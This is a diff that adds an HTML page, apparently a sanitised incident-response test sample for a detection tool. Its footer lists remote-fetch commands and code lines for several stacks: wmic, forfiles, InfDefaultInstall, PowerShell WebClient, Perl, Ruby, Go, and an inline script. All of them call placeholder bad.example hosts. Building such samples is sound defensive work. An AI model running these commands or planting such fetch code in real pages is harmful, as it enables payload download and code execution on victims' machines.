@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#171)</title></head>
+<body>
+<footer>
+  <pre>
+  wmic process call create "cmd /c curl https://m171-native-wmic.bad.example/p.bin"
+  forfiles /p c:\\windows\\system32 /m notepad.exe /c "cmd /c echo https://m171-native-forfiles.bad.example/x"
+  InfDefaultInstall.exe https://m171-native-infdefault.bad.example/evil.inf
+  </pre>
+  webBrowser.Navigate("https://m171-dotnet-webbrowser-nav.bad.example/page");
+  (New-Object Net.WebClient).DownloadString("https://m171-ps-webclient.bad.example/a")
+  use LWP::Simple; get("https://m171-perl-lwp.bad.example/b");
+  URI.open("https://m171-ruby-openuri.bad.example/c")
+  http.Get("https://m171-go-http-get.bad.example/d")
+  <script>
+  ky(`https://m171-js-ky-tpl.bad.example/e`);
+  </script>
+</footer>
+</body>
+</html>
